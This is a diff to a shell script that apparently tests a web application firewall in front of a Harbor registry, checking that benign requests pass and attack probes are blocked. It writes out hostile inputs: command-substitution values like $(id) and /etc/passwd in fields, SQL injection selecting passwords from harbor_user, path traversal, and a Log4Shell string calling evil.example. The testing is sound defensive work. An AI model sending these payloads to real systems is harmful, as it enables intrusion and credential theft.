@@ -55,11 +55,19 @@ pass "registry at a LAN address" -X POST "${json[@]}" \
   -d '{"type":"none","url":"http://192.168.1.5:5000"}' "$api/registries/ping"
 pass "password with special characters" -X PUT "${json[@]}" \
   -d "{\"old_password\":\"x'--;\$(id)|/etc/passwd\",\"new_password\":\"x\"}" "$api/users/0/password"
+# No name, so Harbor answers 400 and creates nothing
+pass "webhook with two secrets" "${json[@]}" -d "{\"name\":\"\",\"targets\":[{\"auth_header\":\"x'--;\$(id)\"},{\"auth_header\":\"x'--;\$(id)\"}]}" \
+  "$api/projects/library/webhook/policies"
 label="waf-test-$$"
 pass "description with a shell command" "${json[@]}" \
   -d "{\"name\":\"$label\",\"scope\":\"g\",\"description\":\"run: docker run -v \$(pwd):/src app\"}" "$api/labels"
-id=$(curl -s "${tls[@]}" -u "$user:$HARBOR_PASSWORD" "$api/labels?scope=g&name=$label" | grep -oE '"id": ?[0-9]+' | grep -oE '[0-9]+' | head -1)
-[ -n "$id" ] && pass "delete" -X DELETE "$api/labels/$id"
+id=$(curl -s "${tls[@]}" -m 30 -u "$user:$HARBOR_PASSWORD" "$api/labels?scope=g&name=$label" | grep -oE '"id": ?[0-9]+' | grep -oE '[0-9]+' | head -1)
+if [ -n "$id" ]; then
+  pass "delete" -X DELETE "$api/labels/$id"
+else
+  echo "FAIL  delete: label $label not found, remove it by hand if it exists"
+  fail=1
+fi
 
 echo "Attacks"
 block "SQL injection" "$api/projects?name=x'%20UNION%20SELECT%20password%20FROM%20harbor_user--"
@@ -70,6 +78,7 @@ block "path traversal" "$url/v2/../api/v2.0/projects"
 block "Log4Shell in a header" -A "\${jndi:ldap://evil.example/a}" "$api/ping"
 block "scanner" -A 'sqlmap/1.8' "$api/ping"
 block "secret file" "$url/.git/config"
+block "sign-in page under another address" -X POST "$url/c/login.json"
 block "TRACE" -X TRACE "$api/ping"
 block "attack in an upload URL" -X PATCH -H 'Content-Type: application/octet-stream' --data-binary x \
   "$url/v2/library/app/blobs/uploads/none?_state=x'%20UNION%20SELECT%20password%20FROM%20harbor_user--"
